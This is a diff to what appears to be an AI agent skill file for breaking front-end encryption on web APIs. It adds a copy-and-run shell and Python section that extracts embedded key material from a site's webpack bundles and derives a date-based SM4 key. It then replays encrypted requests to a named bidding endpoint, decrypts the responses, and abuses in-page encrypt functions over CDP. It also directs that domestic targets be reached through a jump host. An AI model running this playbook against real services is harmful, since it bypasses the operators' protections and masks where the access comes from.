@@ -53,6 +53,57 @@ description: "破解前端加密API协议(SM4/AES, webpack chunk逆向)。触发
 3. **多把公钥是常态，必须挑对**：同一配置里常并存 `passwordEncryptKey.a`(1024-bit)、`passwordEncryptPublicKey`(2048-bit)、`passwordEncryptKey.b`(2048-bit)。用错钥匙**不报算法错，报「密文格式不对」**，极易误判成“加密方式没找对”。按矩阵试：padding `OAEP-SHA256 → OAEP-SHA1 → PKCS1v15`，编码 `base64 → b64url → hex`。发送前先自检密文长度 = 模长（2048 → 256 B / 344 base64 字符）。
 4. **用报错层次定生死**：`mã hóa mật khẩu chưa đúng định dạng` / `invalid ciphertext` / `密码格式错误` = **解密失败（crypto 层）**；一旦变成「账号或密码错误 / 用户名不存在」= **crypto 已过**，之后全是认证问题。两个文案之间的切换才是“加密对了”的铁证，不能拿 HTTP 200 当成功。
 
+## 可直接复制跑的命令
+
+```bash
+H='https://<host>'
+
+# 1) 抓 SPA 入口 + webpack runtime（chunk URL = publicPath + "js/" + 名 + "." + 版本号 + ".js"）
+curl -sk "$H/<app>-view/" -o /tmp/entry.html
+grep -oE '\.p="[^"]+"' /tmp/entry.html
+grep -oE '[a-zA-Z0-9_-]+/[a-zA-Z0-9_-]+\.[0-9]{13}\.js' /tmp/entry.html | head
+
+# 2) 大 chunk 提接口清单（2MB+ 的那个通常装全部业务 API）
+curl -sk "$H/<publicPath>js/<chunk>.<ver>.js" -o /tmp/big.js
+grep -oE 'url:\s*"(/[a-zA-Z]+/[a-zA-Z][^"]*)"' /tmp/big.js | sort -u
+
+# 3) 密钥材料：封装模块顶部的 key 组成常量 + 日期动态段
+grep -oE 'var [a-z]+="[^"]{6,24}",[a-z]+="[^"]{6,24}"' /tmp/big.js
+grep -oE 'getFullYear|getMonth|getDate|YYYYMMDD' /tmp/big.js | sort | uniq -c
+
+# 4) SM4 实现自证（国标向量，不过就别调接口）
+/usr/bin/python3 -c "
+from gmssl.sm4 import CryptSM4, SM4_ENCRYPT
+c=CryptSM4(); c.set_key(bytes.fromhex('0123456789abcdeffedcba9876543210'), SM4_ENCRYPT)
+print(c.crypt_ecb(bytes.fromhex('0123456789abcdeffedcba9876543210')).hex())
+# 期望 681edf34d206965e86b3e94f536e4246
+"
+
+# 5) 重放：GET data=<base64(SM4-ECB-PKCS7(JSON))>，key=(北京日期+密钥串)[:16]
+KEY=$(TZ='Asia/Shanghai' date +%Y%m%d)memberserver /usr/bin/python3 - <<'PY'
+import base64, json, os, urllib.parse, urllib.request
+from gmssl.sm4 import CryptSM4, SM4_ENCRYPT
+c = CryptSM4(); c.set_key(os.environ['KEY'][:16].encode(), SM4_ENCRYPT)
+ct = c.crypt_ecb(json.dumps({"page": 1}).encode())
+url = 'https://<host>/business-proxy/business-bidding/bidRoom/packTable?data=' + urllib.parse.quote(base64.b64encode(ct).decode())
+print(urllib.request.urlopen(url, timeout=15).read().decode()[:300])
+PY
+
+# 6) 响应是裸 base64 → 解密后看**业务码**（HTTP 200 里可能装 401）
+/usr/bin/python3 -c "
+import base64,sys
+from gmssl.sm4 import CryptSM4, SM4_DECRYPT
+c=CryptSM4(); c.set_key(b'<16字节key>', SM4_DECRYPT)
+print(c.crypt_ecb(base64.b64decode(open(sys.argv[1]).read().strip())).decode())
+" /tmp/resp.b64
+
+# 7) WASM oracle（不逆 WASM：页面 context 直接调 window.goEncrypt）
+#    CDP: Runtime.evaluate -> window.goEncrypt(JSON.stringify({...}))
+#    同理适用 window.encrypt / window.jsEncrypt / window.__CRYPTO__ / window.sm4
+```
+
+国内目标按上文「用户偏好」走跳板机执行，本机只写脚本。
+
 ## 陷阱
 - **固定响应密文 = 请求没被服务器认可**(token 头格式/参数缺失),不是解密 key 问题;先检查 Authorization 头怎么生成(JS 里 `headers[k]=Object(a["a"])()` 的 token getter,可能不是裸 token)
 - 先验证加密实现(测试向量)再怀疑 key
